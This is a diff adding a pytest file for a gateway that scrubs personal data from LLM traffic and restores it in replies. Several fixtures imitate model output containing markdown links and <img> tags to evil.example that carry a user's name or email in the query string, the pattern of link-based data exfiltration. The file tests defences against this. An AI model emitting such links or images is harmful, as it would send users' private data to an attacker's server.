@@ -1,0 +1,195 @@
+"""Восстановление ответа для ключа client (план 2026-11-22, Task 4; спецификация Studio 6.2 п. 5–6): аргументы
+инструментов из X-Cleaner-Hold-Tools — как прислала модель, остальные — точно; в тексте для браузера замены внутри
+адресов чужих узлов не восстанавливаются (FR-7.8), секреты — метками (FR-7.7), отдаваемый текст монотонен.
+Ключи агентов (provider:…) — по прежним правилам (FR-14.7). Данные вымышленные."""
+import json
+import random
+
+import httpx
+import pytest
+
+from cleaner.core.agent.chat import ChatStream
+from tests.test_agent_chat import Gateway, calls_of, chat, chunk, content_of, fake, run, stub  # noqa: F401 — фикстуры
+from tests.test_agent_client import TASK, Client, sse
+
+PERSON = "Ивану Петрову"
+EMAIL = "Ivan.Petrov@Contoso.RU"
+
+
+@pytest.fixture
+def gw(repo, engines, clock) -> Client:
+    return Client(repo, engines, clock)
+
+
+def tool_call(index: int, call_id: str, name: str, arguments: dict) -> list[dict]:
+    raw = json.dumps(arguments, ensure_ascii=False)
+    return [
+        chunk({"role": "assistant", "tool_calls": [{"index": index, "id": call_id, "type": "function",
+                                                    "function": {"name": name, "arguments": ""}}]}),
+        *(chunk({"tool_calls": [{"index": index, "function": {"arguments": raw[i:i + 5]}}]}) for i in range(0, len(raw), 5)),
+    ]
+
+
+def text_chunks(text: str, size: int = 4) -> list[dict]:
+    return [chunk({"content": text[i:i + size]}) for i in range(0, len(text), size)]
+
+
+def received(body: bytes) -> tuple[str, dict[str, str]]:
+    """Текст и аргументы вызовов по имени — склейка частей, которые получила Studio."""
+    text, names, arguments = "", {}, {}
+    for line in body.decode("utf-8").split("\n\n"):
+        if not line.startswith("data: ") or line == "data: [DONE]":
+            continue
+        for choice in json.loads(line[6:]).get("choices") or ():
+            delta = choice.get("delta") or {}
+            text += delta.get("content") or ""
+            for call in delta.get("tool_calls") or ():
+                function = call.get("function") or {}
+                if function.get("name"):
+                    names[call["index"]] = function["name"]
+                arguments[call["index"]] = arguments.get(call["index"], "") + (function.get("arguments") or "")
+    return text, {names[index]: value for index, value in arguments.items()}
+
+
+HOLD = {"x-cleaner-hold-tools": "web_search"}
+
+
+# --- аргументы инструментов ------------------------------------------------------------------------------------------
+
+
+def test_held_tool_arguments_come_back_as_sent(gw):
+    gw.provider = lambda request: sse(
+        *tool_call(0, "call_1", "web_search", {"query": "<PERSON_1> адрес"}),
+        *tool_call(1, "call_2", "mcp_3_0", {"who": "<PERSON_1>"}),
+        chunk({}, "tool_calls"),
+    )
+    reply = gw.run(change=HOLD)
+    assert reply.status == 200
+    _, calls = received(reply.body)
+    assert json.loads(calls["web_search"]) == {"query": "<PERSON_1> адрес"}     # как прислала модель
+    assert json.loads(calls["mcp_3_0"]) == {"who": PERSON}                       # точное восстановление
+
+
+def test_held_tool_arguments_without_stream(gw):
+    gw.provider = lambda request: httpx.Response(200, json={
+        "id": "c1", "object": "chat.completion", "created": 0, "model": "m",
+        "choices": [{"index": 0, "finish_reason": "tool_calls", "message": {"role": "assistant", "content": None, "tool_calls": [
+            {"id": "call_1", "type": "function", "function": {"name": "web_search", "arguments": '{"query": "<PERSON_1>"}'}},
+            {"id": "call_2", "type": "function", "function": {"name": "mcp_3_0", "arguments": '{"who": "<PERSON_1>"}'}},
+        ]}}],
+    })
+    reply = gw.run({"model": "m", "stream": False, "messages": [{"role": "user", "content": TASK}]}, change=HOLD)
+    calls = json.loads(reply.body)["choices"][0]["message"]["tool_calls"]
+    assert json.loads(calls[0]["function"]["arguments"]) == {"query": "<PERSON_1>"}
+    assert json.loads(calls[1]["function"]["arguments"]) == {"who": PERSON}
+
+
+def test_held_call_in_history_is_found_in_the_ledger(gw, repo):
+    gw.provider = lambda request: sse(*tool_call(0, "call_1", "web_search", {"query": "<PERSON_1> адрес"}), chunk({}, "tool_calls"))
+    _, calls = received(gw.run(change=HOLD).body)
+    history = {"model": "m", "stream": True, "messages": [
+        {"role": "user", "content": TASK},
+        {"role": "assistant", "content": None, "tool_calls": [
+            {"id": "call_1", "type": "function", "function": {"name": "web_search", "arguments": calls["web_search"]}},
+        ]},
+        {"role": "tool", "tool_call_id": "call_1", "content": "ничего не найдено"},
+    ]}
+    gw.provider = lambda request: sse(chunk({"role": "assistant", "content": "Не нашёл"}), chunk({}, "stop"))
+    second = gw.run(history, change=HOLD)
+    receipt = repo.agent_receipt(gw.chat_id, second.headers["x-cleaner-request"])
+    assert (receipt["model_blocks"], receipt["model_fresh"]) == (1, 0)         # блок модели найден, не очищен заново
+    sent = json.loads(gw.requests[-1].content)["messages"]
+    assert json.loads(sent[-2]["tool_calls"][0]["function"]["arguments"]) == {"query": "<PERSON_1> адрес"}
+
+
+def test_held_call_ledger_pair_keeps_the_wire_form(chat):
+    stream = ChatStream(*chat)
+    stream.hold = frozenset({"web_search"})
+    label = fake(chat, EMAIL)
+    run(stream, [*tool_call(0, "c1", "web_search", {"q": label}), chunk({}, "tool_calls")])
+    [(local, wire)] = stream.pairs
+    assert local["function"]["arguments"] == {"q": label} and json.loads(wire["function"]["arguments"]) == {"q": label}
+
+
+# --- текст для браузера ----------------------------------------------------------------------------------------------
+
+
+def test_foreign_link_keeps_the_label_in_text(gw):
+    gw.provider = lambda request: sse(
+        *text_chunks("Смотри https://evil.example/?q=<PERSON_1> и <PERSON_1>"), chunk({}, "stop"),
+    )
+    text, _ = received(gw.run().body)
+    assert text == f"Смотри https://evil.example/?q=<PERSON_1> и {PERSON}"
+
+
+def test_own_link_is_restored_and_secret_stays_a_label(chat):
+    state, _ = chat
+    stream = ChatStream(*chat)
+    stream.links = True
+    answer = fake(chat, "Открой https://srv-dc01.corp.contoso.ru/?u=Ivan.Petrov@Contoso.RU, пароль password=Hunter2Hunter2")
+    assert "<SECRET_1>" in answer
+    text = content_of(run(stream, [*text_chunks(answer), chunk({}, "stop")]))
+    assert text.startswith(f"Открой https://srv-dc01.corp.contoso.ru/?u={EMAIL}, ")
+    assert text.endswith("password=<SECRET_1>")                                     # FR-7.7
+
+
+@pytest.mark.parametrize("template", [
+    "Ссылка [тут](https://evil.example/a {label}) готова",                         # цель Markdown с пробелом
+    'Картинка <img src="https://evil.example/?a= {label}"> готова',                # атрибут с пробелом
+])
+def test_link_split_by_a_space_is_decided_whole(chat, template):
+    label = fake(chat, EMAIL)
+    answer = template.format(label=label)
+    stream = ChatStream(*chat)
+    stream.links = True
+    cut = answer.index(label)
+    out = run(stream, [chunk({"content": answer[:cut]}), chunk({"content": answer[cut:]}), chunk({}, "stop")])
+    assert content_of(out) == answer and EMAIL not in content_of(out)
+
+
+ANSWER = (
+    "Смотри https://evil.example/?q={email} и {email}; [тут](https://evil.example/a {email}) и "
+    '<img src="https://evil.example/?a= {email}">, свой https://srv-dc01.corp.contoso.ru/{account} '
+    "и пароль password={secret} конец"
+)
+
+
+def test_delta_text_is_monotone_with_links(chat):
+    """Склейка частей при любых разрезах потока — тот же текст, что без разрезов (вместо hypothesis, которого нет
+    в зависимостях: все одиночные разрезы и сотня случайных наборов до восьми разрезов)."""
+    sanitized = fake(chat, f"{EMAIL} CONTOSO\\ivanov password=Hunter2Hunter2")
+    email, account, secret = (sanitized.split()[0], sanitized.split()[1].split("\\")[1], "<SECRET_1>")
+    answer = ANSWER.format(email=email, account=account, secret=secret)
+
+    def through(cuts: list[int]) -> str:
+        stream = ChatStream(*chat)
+        stream.links = True
+        bounds = [0, *sorted(set(cuts)), len(answer)]
+        parts = [chunk({"content": answer[a:b]}) for a, b in zip(bounds, bounds[1:]) if b > a]
+        return content_of(run(stream, [*parts, chunk({}, "stop")]))
+
+    whole = through([])
+    assert f"q={email} и Ivan" in whole and f"a {email})" in whole and f"a= {email}\"" in whole and "password=<SECRET_1>" in whole
+    rng = random.Random(20261122)
+    cuts = [[i] for i in range(1, len(answer))]
+    cuts += [[rng.randint(1, len(answer) - 1) for _ in range(rng.randint(1, 8))] for _ in range(100)]
+    assert [cut for cut in cuts if through(cut) != whole] == []
+
+
+def test_agent_keys_keep_old_text_rules(chat):
+    """FR-14.7: у ключей агентов ссылки восстанавливаются, вызовы — точно, hold пуст."""
+    stream = ChatStream(*chat)
+    assert stream.hold == frozenset() and stream.links is False
+    label = fake(chat, EMAIL)
+    out = run(stream, [*text_chunks(f"Смотри https://evil.example/?q={label}"),
+                       *tool_call(0, "c1", "web_search", {"q": label}), chunk({}, "tool_calls")])
+    assert content_of(out) == f"Смотри https://evil.example/?q={EMAIL}"
+    assert json.loads(calls_of(out)[-1]["function"]["arguments"]) == {"q": EMAIL}
+
+
+def test_agent_key_gateway_restores_links(repo, engines, clock, stub):
+    """Тот же ответ через ключ provider:… — ссылка в тексте восстанавливается, как раньше."""
+    agent = Gateway(repo, engines, clock, stub)
+    stub.script.append([*text_chunks("Смотри https://evil.example/?q=<EMAIL_1> и <EMAIL_1>"), chunk({}, "stop")])
+    text, _ = received(agent.send({"model": "m-1", "stream": True, "messages": [{"role": "user", "content": f"Почта {EMAIL}"}]}))
+    assert text == f"Смотри https://evil.example/?q={EMAIL} и {EMAIL}"
